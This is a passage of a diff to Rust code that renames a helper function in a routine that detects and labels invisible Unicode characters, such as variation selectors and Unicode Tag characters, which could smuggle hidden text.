+        return Some(codepoint_name(ch, &format!("VS{}", cp - 0xFE00 + 1)));
     }
     if (0xE0100..=0xE01EF).contains(&cp) {
-        return Some(codepoint_marker(ch, &format!("VS{}", cp - 0xE0100 + 17)));
+        return Some(codepoint_name(ch, &format!("VS{}", cp - 0xE0100 + 17)));
     }
 
     // Unicode Tags block (U+E0000..=U+E007F): invisible ASCII tag smuggling.
     if (0xE0000..=0xE007F).contains(&cp) {
         if cp == 0xE0001 {
-            return Some(codepoint_marker(ch, "LANG TAG"));
+            return Some(codepoint_name(ch, "LANG TAG"));
         }
         if cp == 0xE007F {
-            return Some(codepoint_marker(ch, "CANCEL TAG"));
+            return Some(codepoint_name(ch, "CANCEL TAG"));
         }
         if (0xE0020..=0xE007E).contains(&cp) {
             let ascii = (cp - 0xE0000) as u8 as char;
-            return Some(codepoint_marker(ch, &format!("TAG '{ascii}'")));
+            return Some(codepoint_name(ch, &format!("TAG '{ascii}'")));
         }
-        return Some(codepoint_marker(ch, "TAG"));
+        return Some(codepoint_name(ch, "TAG"));
     }
 
     // The rest of U+E0000..=U+E0FFF: unassigned, and drawn as nothing by fonts
     // (Default_Ignorable_Code_Point), so 3,600 more invisible values that could carry data.
     if (0xE0000..=0xE0FFF).contains(&cp) {
-        return Some(codepoint_marker(ch, "INVISIBLE"));
+        return Some(codepoint_name(ch, "INVISIBLE"));
     }
 
     None
